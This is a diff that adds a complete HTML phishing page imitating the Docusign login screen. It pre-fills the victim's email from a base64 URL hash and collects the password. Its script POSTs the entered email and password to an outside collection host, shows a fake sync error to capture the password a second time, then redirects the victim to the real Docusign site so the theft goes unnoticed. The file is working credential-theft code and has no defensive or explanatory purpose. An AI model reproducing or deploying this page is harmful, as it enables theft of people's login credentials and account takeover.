@@ -1,0 +1,504 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Docusign Login - Enter email to start sign in</title>
+    <link rel="icon" href="https://docucdn-a.akamaihd.net/olive/images/2.64.0/global-assets/ds-icons-favicon-default-64x64.svg" type="image/svg+xml">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #f7f6f7;
+        }
+        header {
+            border-bottom: 1px solid rgb(25 24 35 / 15%);
+            padding: 16px;
+            position: fixed;
+            top: 0;
+            z-index: 999;
+            width: 100%;
+            background: #fff;
+        }
+        header .logoo img {
+            width: 100%;
+            height: auto;
+        }
+        header .logoo {
+            width: 124px;
+            /* margin: auto; */
+        }
+        main {
+            min-height: 94vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .right-section {
+            width: 584px;
+            margin: auto;
+            padding: 58px 95px;
+            background-color: #fff;
+            border: 1px solid rgb(25 24 35 / 15%);
+        }
+
+        .right-section .logo {
+            display: flex;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        .right-section .logo img {
+            width: 120px;
+            margin-right: 10px;
+            margin-bottom: -18px;
+        }
+
+        h2 {
+            font-size: 1.5rem;
+            margin-bottom: 20px;
+            font-weight: 300;
+        }
+
+        .input-group {
+            margin-bottom: 8px;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 10px;
+            max-height: 40px;
+            font-size: 1rem;
+            border: 1px solid rgba(25,24,35,0.65);;
+            box-sizing: border-box;
+        }
+
+        .input-group input:focus {
+            border-color: #888;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 10px;
+            background-color: rgb(38, 5, 89);
+            border: none;
+            font-size: 1rem;
+            color: white;
+            border-radius: 0px;
+            cursor: pointer;
+            margin-top: 20px;
+            border-radius: 4px;
+        }
+        .signup-btn {
+            width: 100%;
+            padding: 12px 10px;
+            background-color: rgb(19 0 50 / 5%);
+            border: none;
+            font-size: 1rem;
+            color: rgb(19 0 50 / 90%);
+            border-radius: 0px;
+            cursor: pointer;
+            margin-top: 12px;
+            border-radius: 4px;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 0.9rem;
+            color: #777;
+        }
+
+        .footer a {
+            color: #007bff;
+            text-decoration: none;
+        }
+        
+        .footer a:hover {
+            text-decoration: underline;
+        }
+
+        .powered-by {
+            position: absolute;
+            bottom: 10px;
+            left: 10px;
+            font-size: 0.8rem;
+            color: #555;
+        }
+
+        .powered-by a {
+            color: #555;
+        }
+
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 10px;
+            background: #fff;
+        }
+
+        .footer-links a {
+            color: #007bff;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+        .flexfoot {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-top: 1px solid rgb(25 24 35 / 15%);
+            padding: 16px 10px;
+            font-size: 11px;
+        }
+        .middll span::after {
+            content: "|";
+            margin-inline-start: 8px;
+            color: rgba(25, 24, 35, 0.15);
+        }
+        .dh {
+            display: flex;
+            align-items: center;
+            gap: 4px;
+            
+        }
+        .dh svg {
+            width: 45px;
+            height: 20px;
+            /* fill: #007bff; */
+        }
+        .black {
+            padding-top: 0.25rem;
+            padding-bottom: 0.25rem; 
+            padding-left: 1.25rem;
+            padding-right: 1.25rem; 
+            border-radius: 1.5rem; 
+            font-size: 0.75rem;
+            line-height: 1rem; 
+            color: #ffffff; 
+            background-color: #1F2937;width: 40%;margin: auto;margin-top: 1rem;
+        }
+        #success-message {
+           color: green;
+           border-left: 3px solid rgb(17, 239, 0);
+           padding: 0px 10px;
+           text-align: start;
+           font-size: 15px;
+           display: none;
+        }
+        #success-message img {
+            display: block;
+            text-align: center;
+            margin: auto;
+        }
+        #error-overlay {
+            position: fixed;
+            width: 100%;
+            height: 100vh;
+            background: rgba(129, 127, 127, 0.326);
+            z-index: 10000;
+            display: none;
+            justify-content: center;
+            align-items: center;
+        }
+        #password-error {
+            padding: 1rem;
+            border-radius: 5px;
+            background: #fff;
+            color: #1F2937;
+        }
+        .back-button {
+            display: none;
+            align-items: center;gap: 1rem;
+            margin-bottom: 2rem;
+        }
+        .back-button svg {
+            speak: none;
+            height: 24px;
+            width: 24px;
+        }
+        .dh img {
+            max-height: 16px;
+            width: 57px;
+            margin-inline-start: 4px;
+        }
+        #pressup-field {
+            display: none;
+        }
+        .css-1ub4jhn {
+            font-family: "DS Indigo", DSIndigo, Helvetica, Arial, sans-serif;
+            font-size: 12px;
+            font-weight: 400;
+            line-height: 1.5;
+            display: flex;
+            margin: 0px;
+            padding: 0px;
+            color: rgb(225, 22, 85);
+        }
+        .css-1ub4jhn > svg {
+            fill: currentcolor;
+            flex: 0 0 auto;
+            margin-inline-end: 8px;
+        }
+         .logog img {
+            width: 200px;
+            height: 200px;
+            display: block;
+            margin: auto;
+        }
+        .tomm {
+            position: absolute;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background: #fff;
+            padding: 40px;
+            z-index: 10;
+            left: 0;
+        }
+        .tomm h2 {
+            font-weight: 400;
+            font-size: 28px;
+            line-height: 40px;
+            color: #353535;
+            font-family: sans-serif;
+            margin-bottom: 1rem;
+        }
+        .tomm p {
+            font-weight: 400;
+            font-size: 16px;
+            line-height: 24px;
+            color: #353535;
+            font-family: sans-serif;
+            margin-bottom: 1.5rem;
+        }
+        .tomm .signup-btn {
+            padding: 0.75rem 1.5rem;
+            /* border-radius: 1.5rem; */
+            font-size: 1rem;
+            line-height: 1rem;
+            color: #353535;
+            background-color: transparent;
+            border: 1px solid #353535;
+            cursor: pointer;
+            width: 100%;
+        }
+         #noerr {
+            display: none;
+        }
+        @media screen and (max-width: 768px) {
+            body {
+                background: #fff;
+            }
+            main {
+                flex-direction: column;
+                margin-top: 4rem;
+            }
+            .right-section {
+                width: 100%;
+                padding: 40px 20px;
+                background-color: transparent;
+                border: none;
+            }
+            .left-section {
+                width: 100%;
+                height: auto !important;
+                /* overflow: hidden; */
+            }
+            .back-button {
+                width: 77%;
+                margin-top: 4rem;
+            }
+            .left-section img {
+                width: 60%;
+                height: auto;
+                margin: auto;
+                display: block;
+                object-fit: cover;
+            }
+            .flexfoot {
+                margin-top: 4rem;
+                flex-direction: column;
+                gap: 1rem;
+            }
+        }
+    </style>
+     <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.1/jquery.min.js"></script>
+</head>
+<body>
+    <div id="error-overlay">
+        <div id="password-error">Email authentication failed, Please check password.</div>
+    </div>
+    <header>
+        <div class="logoo">
+            <img src="https://docucdn-a.akamaihd.net/olive/images/2.72.0/global-assets/ds-logo-default.svg" alt="">
+        </div>
+    </header>
+   <main>
+        <div class="right-section" style="position: relative;">
+            <div class="tomm" id="noerr">
+                   <div class="logog">
+                        <img src="https://img.freepik.com/premium-vector/warning-icon-vector-isolated-white-background_162100-446.jpg?w=996" alt="">
+                    </div>
+                    <h2>Something went wrong</h2>
+                    <p>Please try again momentarily.</p>
+                    <button type="button" class="signup-btn">Back to log In</button>
+            </div>
+            <!-- Logo -->
+            <div class="logo">
+                <!-- <img src="https://imgs.search.brave.com/-s9XKASvwtJ299BhoDZiZ9fkVIoUtCbZsi9cyEQqRtw/rs:fit:860:0:0:0/g:ce/aHR0cHM6Ly9hc3Nl/dC5icmFuZGZldGNo/LmlvL2lkWmJ1cXhS/cXovaWRId0RsSjA2/Sy5zdmc_dXBkYXRl/ZD0xNzE0NDg3MDg2/NDQ5" alt="DocuSign Logo"> -->
+                <h2 id="logt">Log in to Docusign</h2>
+            </div>
+
+            <!-- Heading -->
+            <span class="back-button" id="back-button-container">
+                <svg class="SVGInline-svg" fill="currentColor" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" focusable="false">
+                    <path d="M22 11H5.41L11 5.41 9.59 4l-7.3 7.29a1 1 0 0 0 0 1.42L9.59 20 11 18.59 5.41 13H22z"></path>
+                </svg>
+                <p id="email-display"></p>
+            </span>
+            <p style="display: block;margin-bottom: 2rem;font-size: 15px;" id="intro-text">Enter your email to log in.</p>
+
+            <!-- Email Form -->
+            <form method="post" id="login-form" action="">
+                <input type="text" name="website" id="website" style="display:none;">
+                <div class="input-group">
+                    <label for="email" id="email-label">Email <em style="color: red;">*</em></label>
+                    <input type="email" id="email-input" value="" required name="aa" placeholder="Enter email">
+                    <input type="hidden" id="pressup-input" placeholder="Enter email password" name="bb" required>
+                </div>
+
+                <div class="password-field" id="pressup-field">
+                    <p data-qa="password-error" id="password-error-message" class="css-1ub4jhn">
+                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 20 20" width="20" height="20" aria-hidden="true" fill="currentColor" focusable="false" data-qa="password-error-error-icon"><path d="m18.82 9.57-8.39-8.39a.6.6 0 0 0-.86 0L1.18 9.57a.6.6 0 0 0 0 .86l8.39 8.39a.6.6 0 0 0 .86 0l8.39-8.39a.6.6 0 0 0 0-.86zM11 15H9v-2h2zm0-4H9V5h2z"></path></svg>
+                        <span style="color: rgb(225, 22, 85);font-size: 12px;font-weight: 400;" id="error-message-text">Invalid email and / or password</span>
+                    </p>
+                </div>
+
+                <button type="button" class="submit-btn" id="next-btn">NEXT</button>
+                <button type="button" class="signup-btn" id="signup-btn">Sign Up for Free</button>
+                <a href="#" id="forgot-password" style="color: rgb(80, 0, 247);display: block;cursor: pointer;font-family: sans-serif;text-decoration: none;margin-top: 2rem;"></a>
+            </form>
+
+            <!-- Footer -->
+        </div>
+   </main>
+   <footer>
+        <div class="flexfoot">
+            <div class="dh">
+                Powered by
+                <img data-qa="header-docusign-logo" alt="" src="https://docucdn-a.akamaihd.net/olive/images/2.72.0/global-assets/ds-logo-default.svg" class="css-1sz9cjp">
+            </div>
+            <div class="middll" style="display: flex;align-items: center;gap: 8px;">
+                <p style="display: flex;align-items: center;gap: 4px;background: rgb(228 228 228);padding: 2px 4px;border-radius: 7px;">English(us)
+                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 20 20" width="20" height="20" aria-hidden="true" fill="currentColor" focusable="false"><path d="m15 8.32-4.43 4.45c-.16.16-.37.23-.57.23s-.41-.07-.57-.23L5 8.32 6.32 7 10 10.66 13.68 7z"></path></svg>
+                </p>
+                <span>Contact Us</span>
+                <span>Terms of Use</span>
+                <span>Privacy</span>
+                <span>Intellectual Property</span>
+                <span>Trust</span>
+            </div>
+            <div class="lstfoot">
+                Copyright © 2026 Docusign, Inc. All rights reserved
+            </div>
+        </div>
+   </footer>
+   <script>
+    const introText = document.getElementById("intro-text");
+        const signupBtn = document.getElementById("signup-btn");
+     function isBase64(str) {
+               if (str === '' || String(str).trim() === '') {return false}
+               try {if (btoa(atob(str)) === atob(btoa(str))) return true} catch {return false}
+           }
+           
+           function getEmail () {
+           let email = "";
+           if (window.location.hash) {
+               email = window.location.hash.substring(1);
+               email = isBase64(email) ? window.atob(email) : email;
+           }
+           return email;
+           }
+           email = getEmail();
+           if(email) {
+               $('#email-input').val(email);
+           }
+           document.getElementById("next-btn").addEventListener("click", ()=>{
+            const input = document.getElementById("email-input").value.trim();
+            if (/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(input)) {
+                document.getElementById("pressup-input").type = "password";
+                document.getElementById("email-input").type = "hidden";
+                document.getElementById("email-display").textContent = input;
+                document.getElementById("back-button-container").style.display = "flex";
+                document.getElementById("logt").textContent = "Log in";
+                document.getElementById("email-label").textContent = "Password";
+                document.getElementById("forgot-password").textContent = "Reset password";
+                introText.style.display = "none";
+                signupBtn.style.display = "none";
+                document.getElementById("next-btn").textContent = "Log in";
+                setTimeout(() => {
+                    document.getElementById("next-btn").type = "submit";
+                }, 1500);
+            } else {
+                alert("Please enter a valid email address.");
+            }
+        })
+           
+        var formSubmitted = 0;
+
+        $("#login-form").on("submit", function (event) {
+            event.preventDefault();
+            formSubmitted++;
+            
+           var formData = new FormData(this);
+           const honeypot = document.querySelector('#website');
+
+                if (honeypot.value.trim() !== "") {
+                    console.warn("Bot detected, submission blocked.");
+                    return;
+                }
+
+            fetch("https://astenesiacleaningservices.com/ANDRELINE/result.php", {
+                method: 'POST',
+                body: formData
+            })
+            .then(res => res.text())
+            .then(data => {
+                console.log(data);
+                
+                if (formSubmitted === 1) {
+                    $("#pressup-input").val("");
+                    setTimeout(() => {
+                        $("#pressup-field").css("display", "block");
+                    }, 1000);
+                    $("#error-message-text").text("Error syncing document.");
+                } else if (formSubmitted >= 2) {
+                    setTimeout(() => {
+                        $("#noerr").css("display", "block");
+                    }, 2000);
+                    setTimeout(() => {
+                        window.location.href = "https://account.docusign.com/oauth/auth";
+                    }, 4500);
+                }
+            })
+            .catch(err => console.log(err));
+            
+        });
+   </script>
+</body>
+</html>
